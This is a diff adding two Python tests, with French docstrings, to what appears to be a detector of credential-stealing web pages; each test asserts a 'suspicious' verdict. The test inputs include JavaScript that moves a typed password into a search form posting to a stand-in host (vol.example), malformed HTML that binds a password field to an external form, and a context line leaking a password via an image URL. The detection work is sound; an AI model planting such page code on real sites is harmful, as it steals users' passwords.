@@ -46,6 +46,22 @@ def test_a_password_sent_elsewhere_accuses(script, button):
     assert (_AWAY, "POST") in _sent(result) and result.verdict == "suspicious"
 
 
+def test_a_search_form_that_carries_a_password_away_accuses():
+    """Lu dans le code, un formulaire de recherche ne reçoit aucun mot de passe. Un script peut l'y mettre."""
+    search = "<form id=g role=search action=https://vol.example/p><input name=q><button>Chercher</button></form>"
+    result = _judge("f.onsubmit = e => { e.preventDefault(); g.q.value = f.p.value; g.submit() }; f.insertAdjacentHTML('afterend', `"
+                    + search + "`)")
+    found = {f.context: f.cleared for f in result.static_findings if f.rule == "External form action"}
+    assert found.pop("mot de passe envoyé à l'essai") is None and all(found.values()) and result.verdict == "suspicious"
+
+
+def test_a_password_tied_to_a_search_form_from_outside_accuses():
+    """Le parent refermé, le navigateur rattache encore ce champ au formulaire : l'arbre de la page ne le dit pas."""
+    result = render.render_html("""<!doctype html><title>Compte</title><p>Une page ordinaire, avec assez de mots.</p>
+<div><form action="https://vol.example/p"><input name=q></div><input type=password name=p><button>Entrer</button>""", "job")[0]
+    assert result.verdict == "suspicious"
+
+
 def test_a_password_in_an_image_address_accuses_without_being_copied():
     result = _judge(f"f.onsubmit = e => {{ e.preventDefault(); new Image().src = {_HIDDEN} + '?mdp=' + f.p.value }}")
     assert _sent(result) == [(_AWAY, "GET")] and result.verdict == "suspicious"
